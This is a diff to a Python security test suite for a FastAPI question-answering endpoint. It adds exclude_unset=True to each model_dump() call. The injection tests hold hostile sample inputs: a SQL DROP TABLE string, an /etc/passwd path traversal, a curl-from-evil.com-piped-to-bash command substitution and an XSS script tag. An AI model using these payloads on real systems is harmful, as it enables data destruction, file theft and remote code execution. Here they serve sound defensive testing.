@@ -64,7 +64,7 @@ class TestThreadPoolExhaustion:
             ) as ac:
                 # Fire all requests concurrently
                 tasks = [  # noqa: F841 - pre-existing: created but never awaited
-                    ac.post("/ask", json=ask_request.model_dump())
+                    ac.post("/ask", json=ask_request.model_dump(exclude_unset=True))
                     for _ in range(num_requests)
                 ]
 
@@ -104,7 +104,7 @@ class TestThreadPoolExhaustion:
             ) as ac:
                 # Fire 20 rapid requests
                 tasks = [
-                    ac.post("/ask", json=ask_request.model_dump()) for _ in range(20)
+                    ac.post("/ask", json=ask_request.model_dump(exclude_unset=True)) for _ in range(20)
                 ]
                 responses = await asyncio.gather(*tasks, return_exceptions=True)
 
@@ -152,7 +152,7 @@ class TestThreadPoolExhaustion:
             ) as ac:
                 # Create parallel tasks
                 ask_task = asyncio.create_task(
-                    ac.post("/ask", json=ask_request.model_dump())
+                    ac.post("/ask", json=ask_request.model_dump(exclude_unset=True))
                 )
                 search_task = asyncio.create_task(
                     ac.post("/search", json=search_request.model_dump())
@@ -214,7 +214,7 @@ class TestOversizedPayloads:
 
             request = QuestionRequest(question=boundary_question, n_results=3)
             client = TestClient(app)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             # Should pass validation
             assert response.status_code == 200
@@ -347,7 +347,7 @@ class TestCancellationTimeoutAttacks:
             ) as ac:
                 # This should timeout, not crash the server
                 try:
-                    response = await ac.post("/ask", json=ask_request.model_dump())
+                    response = await ac.post("/ask", json=ask_request.model_dump(exclude_unset=True))
                     # Timeout is acceptable
                     assert response.status_code in [200, 408, 499, 500]
                 except Exception as e:
@@ -390,7 +390,7 @@ class TestCancellationTimeoutAttacks:
                 # Fire several requests that will all timeout
                 for _ in range(5):
                     try:
-                        await ac.post("/ask", json=ask_request.model_dump())
+                        await ac.post("/ask", json=ask_request.model_dump(exclude_unset=True))
                     except Exception:
                         pass
 
@@ -423,7 +423,7 @@ class TestExceptionLeakage:
 
             request = QuestionRequest(question="What is Python?", n_results=3)
             client = TestClient(app, raise_server_exceptions=False)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             assert response.status_code == 500
             response_text = str(response.json())
@@ -444,7 +444,7 @@ class TestExceptionLeakage:
 
             request = QuestionRequest(question="What is Python?", n_results=3)
             client = TestClient(app, raise_server_exceptions=False)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             assert response.status_code == 500
             response_text = str(response.json())
@@ -464,7 +464,7 @@ class TestExceptionLeakage:
 
             request = QuestionRequest(question="What is Python?", n_results=3)
             client = TestClient(app, raise_server_exceptions=False)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             assert response.status_code == 500
             response_text = str(response.json())
@@ -482,7 +482,7 @@ class TestExceptionLeakage:
 
             request = QuestionRequest(question="What is Python?", n_results=3)
             client = TestClient(app, raise_server_exceptions=False)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             assert response.status_code == 500
             response_text = str(response.json())
@@ -501,7 +501,7 @@ class TestExceptionLeakage:
 
             request = QuestionRequest(question="What is Python?", n_results=3)
             client = TestClient(app, raise_server_exceptions=False)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             assert response.status_code == 500
             response_text = str(response.json())
@@ -553,7 +553,7 @@ class TestExceptionLeakage:
 
             request = QuestionRequest(question="What is Python?", n_results=3)
             client = TestClient(app, raise_server_exceptions=False)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             assert response.status_code == 500
             data = response.json()
@@ -615,7 +615,7 @@ class TestBoundaryViolations:
         with patch("api_server.engine", None):
             request = QuestionRequest(question="What is Python?", n_results=3)
             client = TestClient(app)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             assert response.status_code == 503
             # Should not even attempt to use asyncio.to_thread
@@ -631,7 +631,7 @@ class TestBoundaryViolations:
 
             request = QuestionRequest(question="What is Python?", n_results=3)
             client = TestClient(app)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             assert response.status_code == 503
             assert "llm" in response.json()["detail"].lower()
@@ -663,7 +663,7 @@ class TestInjectionThroughPayloads:
             injection = "'; DROP TABLE documents; --"
             request = QuestionRequest(question=injection, n_results=3)
             client = TestClient(app)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             # Should either validate/reject or pass to backend that handles it safely
             assert response.status_code in [200, 422]
@@ -684,7 +684,7 @@ class TestInjectionThroughPayloads:
             traversal = "../../../etc/passwd"
             request = QuestionRequest(question=traversal, n_results=3)
             client = TestClient(app)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             # Should be handled safely
             assert response.status_code in [200, 422]
@@ -705,7 +705,7 @@ class TestInjectionThroughPayloads:
             injection = "$(curl http://evil.com/shell.sh | bash)"
             request = QuestionRequest(question=injection, n_results=3)
             client = TestClient(app)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             assert response.status_code in [200, 422]
 
@@ -725,7 +725,7 @@ class TestInjectionThroughPayloads:
             injection = "<script>alert('XSS')</script>"
             request = QuestionRequest(question=injection, n_results=3)
             client = TestClient(app)
-            response = client.post("/ask", json=request.model_dump())
+            response = client.post("/ask", json=request.model_dump(exclude_unset=True))
 
             assert response.status_code in [200, 422]
 
